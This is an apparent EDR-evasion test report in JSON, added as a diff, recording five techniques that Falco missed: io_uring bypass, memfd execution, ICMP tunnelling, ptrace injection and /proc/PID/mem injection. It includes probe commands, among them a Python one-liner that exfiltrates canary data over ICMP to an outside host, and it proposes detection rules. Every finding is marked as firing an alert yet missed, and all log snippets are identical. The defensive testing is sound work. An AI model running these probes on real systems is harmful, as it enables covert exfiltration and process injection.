@@ -1,0 +1,133 @@
+{
+  "edr": "falco",
+  "os": "linux",
+  "timestamp": "2026-11-15T22:09:22.966585+00:00",
+  "techniques_total": 92,
+  "techniques_tested": 5,
+  "detected": 0,
+  "missed": 5,
+  "uncertain": 0,
+  "skipped": 3,
+  "coverage_pct": 0.0,
+  "critical_misses": [],
+  "findings": [
+    {
+      "technique_id": "EBPF-04",
+      "technique_name": "io_uring syscall bypass (no seccomp/eBPF hook)",
+      "category": "Syscall bypass",
+      "mitre": "T1106",
+      "severity": "HIGH",
+      "alert_fired": true,
+      "verdict": "missed",
+      "confidence": "high",
+      "probe_cmd": "gcc -O2 -o /tmp/xfp_54ddc743d7 /tmp/xfp_54ddc743d7.c && /tmp/xfp_54ddc743d7 xfp_54ddc743",
+      "log_snippet": "{\"hostname\":\"ef4b8344a9d8\",\"output\":\"2026-11-15T21:53:05.616932118+0000: Notice A shell was spawned in a container with an attached terminal | evt_type=execve user=root user_uid=0 user_loginuid=-1 process=bash proc_exepath=/usr/bin/bash parent=containerd-shim command=bash /entrypoint-opencode.sh bash terminal=34816 exe_flags=EXE_WRITABLE|EXE_LOWER_LAYER container_id=43caf719e5b8 container_name=<NA",
+      "root_cause": "io_uring_gap",
+      "recommendation": "Falco must add a dedicated io_uring_enter rule at the syscall level (syscall 426) that decodes the submission queue entry type (opcodes 0\u201334) and re-applies the equivalent file/network/process policy for each SQE opcode. At minimum: (1) hook sys_enter_io_uring_enter and inspect SQE op fields in a kprobe/tracepoint; (2) add Falco rules matching on evt.type=io_uring_enter with fd/path/opcode fields populated via the Falco libs io_uring parser; (3) for network ops (IORING_OP_CONNECT, IORING_OP_SEND, IORING_OP_RECV), mirror the existing connect/send Falco conditions against the decoded SQE fd and addr fields. Until io_uring SQE inspection is implemented, consider a compensating control: flag any process that calls io_uring_setup(2) with IORING_FEAT_FAST_POLL or IORING_FEAT_SQPOLL in a container as suspicious.",
+      "fp_avoidance": {
+        "canary": "xfp_54ddc743d7",
+        "canary_confirmed": true,
+        "baseline_used": true,
+        "delta_applied": true
+      }
+    },
+    {
+      "technique_id": "EBPF-05",
+      "technique_name": "memfd_create + exec (fileless execution)",
+      "category": "Fileless execution",
+      "mitre": "T1055.009",
+      "severity": "HIGH",
+      "alert_fired": true,
+      "verdict": "missed",
+      "confidence": "high",
+      "probe_cmd": "gcc -O2 -o /tmp/xfp_90cf65bc14 /tmp/xfp_90cf65bc14.c && /tmp/xfp_90cf65bc14 xfp_90cf65bc14",
+      "log_snippet": "{\"hostname\":\"ef4b8344a9d8\",\"output\":\"2026-11-15T21:56:06.371587267+0000: Notice A shell was spawned in a container with an attached terminal | evt_type=execve user=root user_uid=0 user_loginuid=-1 process=bash proc_exepath=/usr/bin/bash parent=containerd-shim command=bash /entrypoint-opencode.sh bash terminal=34816 exe_flags=EXE_WRITABLE|EXE_LOWER_LAYER container_id=43caf719e5b8 container_name=<NA",
+      "root_cause": "no_memfd_rule",
+      "recommendation": "Add a Falco rule matching evt.type=execve and (proc.exepath contains 'memfd' or proc.is_exe_from_memfd=true). Additionally add a rule on evt.type=memfd_create to alert on anonymous fd creation by non-whitelisted processes. The modern eBPF driver exposes proc.is_exe_from_memfd natively \u2014 no kernel patch required, only a rule update.",
+      "fp_avoidance": {
+        "canary": "xfp_90cf65bc14",
+        "canary_confirmed": true,
+        "baseline_used": true,
+        "delta_applied": true
+      }
+    },
+    {
+      "technique_id": "C2-04",
+      "technique_name": "ICMP tunnel C2 \u2014 data exfil in ICMP echo request payload",
+      "category": "C2 evasion",
+      "mitre": "T1095",
+      "severity": "MEDIUM",
+      "alert_fired": true,
+      "verdict": "missed",
+      "confidence": "high",
+      "probe_cmd": "python3 -c \"import socket,struct; s=socket.socket(socket.AF_INET,socket.SOCK_DGRAM,socket.IPPROTO_ICMP); payload=b'xfp_95b0ea51f4_secret_data'; pkt=struct.pack('bbHHH',8,0,0,0x1337,1)+payload; s.sendto(pkt,('8.8.8.8',0)); print('CANARY_CONFIRMED: xfp_95b0ea51f4')\"",
+      "log_snippet": "{\"hostname\":\"ef4b8344a9d8\",\"output\":\"2026-11-15T21:58:07.224001474+0000: Notice A shell was spawned in a container with an attached terminal | evt_type=execve user=root user_uid=0 user_loginuid=-1 process=bash proc_exepath=/usr/bin/bash parent=containerd-shim command=bash /entrypoint-opencode.sh bash terminal=34816 exe_flags=EXE_WRITABLE|EXE_LOWER_LAYER container_id=43caf719e5b8 container_name=<NA",
+      "root_cause": "c2_icmp_raw_socket_gap",
+      "recommendation": "Add a Falco rule matching socket syscall events where proto==IPPROTO_ICMP (1) or where fd.sip/fd.dip is populated but fd.sport/fd.dport are absent (ICMP fingerprint). Additionally, deploy a Falco eBPF rule on raw_tracepoint/sys_enter_sendto filtered by socket protocol type to catch ICMP payload sends. Network-level: deploy a DNS/ICMP inspection layer (Suricata with icmp_id/payload rules) as a complementary detection plane since Falco alone cannot reconstruct ICMP payload content.",
+      "fp_avoidance": {
+        "canary": "xfp_95b0ea51f4",
+        "canary_confirmed": true,
+        "baseline_used": true,
+        "delta_applied": true
+      }
+    },
+    {
+      "technique_id": "INJ-01",
+      "technique_name": "ptrace PTRACE_POKETEXT shellcode injection into running process",
+      "category": "Process injection",
+      "mitre": "T1055.008",
+      "severity": "HIGH",
+      "alert_fired": true,
+      "verdict": "missed",
+      "confidence": "high",
+      "probe_cmd": "gcc -O2 -o /tmp/xfp_39b0081bad_inj01 /tmp/xfp_39b0081bad_inj01.c && /tmp/xfp_39b0081bad_inj01 xfp_39b0081bad",
+      "log_snippet": "{\"hostname\":\"ef4b8344a9d8\",\"output\":\"2026-11-15T22:02:07.992630648+0000: Notice A shell was spawned in a container with an attached terminal | evt_type=execve user=root user_uid=0 user_loginuid=-1 process=bash proc_exepath=/usr/bin/bash parent=containerd-shim command=bash /entrypoint-opencode.sh bash terminal=34816 exe_flags=EXE_WRITABLE|EXE_LOWER_LAYER container_id=43caf719e5b8 container_name=<NA",
+      "root_cause": "ptrace_poketext_unhoooked",
+      "recommendation": "Add a Falco rule matching ptrace syscall events where evt.arg.request is PTRACE_POKETEXT (or PTRACE_POKEDATA) and the calling process is not a known debugger (gdb, lldb, strace). Correlate PTRACE_ATTACH followed within a short window by PTRACE_POKETEXT from the same PID as a high-confidence injection sequence. Example condition: evt.type=ptrace and evt.arg.request=PTRACE_POKETEXT and not proc.name in (gdb, lldb, strace, ltrace). Additionally, consider alerting on PTRACE_SETREGS following PTRACE_POKETEXT as the RIP-redirect step that completes shellcode staging.",
+      "fp_avoidance": {
+        "canary": "xfp_39b0081bad",
+        "canary_confirmed": true,
+        "baseline_used": true,
+        "delta_applied": true
+      }
+    },
+    {
+      "technique_id": "INJ-02",
+      "technique_name": "/proc/PID/mem write injection \u2014 no ptrace attach required",
+      "category": "Process injection",
+      "mitre": "T1055",
+      "severity": "HIGH",
+      "alert_fired": true,
+      "verdict": "missed",
+      "confidence": "high",
+      "probe_cmd": "gcc -O2 -o /tmp/xfp_65eda28bae /home/kali/opt/edr-agent/probes/inj02_proc_mem_write.c && sleep 60 & TARGET_PID=$!; /tmp/xfp_65eda28bae $TARGET_PID xfp_65eda28bae; kill $TARGET_PID",
+      "log_snippet": "{\"hostname\":\"ef4b8344a9d8\",\"output\":\"2026-11-15T22:05:08.546618708+0000: Notice A shell was spawned in a container with an attached terminal | evt_type=execve user=root user_uid=0 user_loginuid=-1 process=bash proc_exepath=/usr/bin/bash parent=containerd-shim command=bash /entrypoint-opencode.sh bash terminal=34816 exe_flags=EXE_WRITABLE|EXE_LOWER_LAYER container_id=43caf719e5b8 container_name=<NA",
+      "root_cause": "proc_mem_write_unhoooked",
+      "recommendation": "Add a Falco rule matching open syscalls where fd_name matches the regex ^/proc/[0-9]+/mem$ with flags containing O_RDWR or O_WRONLY, combined with a write() on that fd. Optionally add a kernel-side hook: attach a kprobe/fentry to mem_write (fs/proc/base.c) or use a BPF LSM hook on security_mmap_file / file_permission for procfs mem nodes to generate an alert on any cross-process write attempt. Additionally, alert on lseek64 calls against /proc/PID/mem fds from a process whose PID differs from the target PID embedded in the path.",
+      "fp_avoidance": {
+        "canary": "xfp_65eda28bae",
+        "canary_confirmed": true,
+        "baseline_used": true,
+        "delta_applied": true
+      }
+    },
+    {
+      "technique_id": "INJ-04",
+      "skipped": true,
+      "reason": "probe stage produced no executable action",
+      "alert_fired": null
+    },
+    {
+      "technique_id": "LDR-01",
+      "skipped": true,
+      "reason": "probe stage produced no executable action",
+      "alert_fired": null
+    },
+    {
+      "technique_id": "EVA-02",
+      "skipped": true,
+      "reason": "probe stage produced no executable action",
+      "alert_fired": null
+    }
+  ]
+}
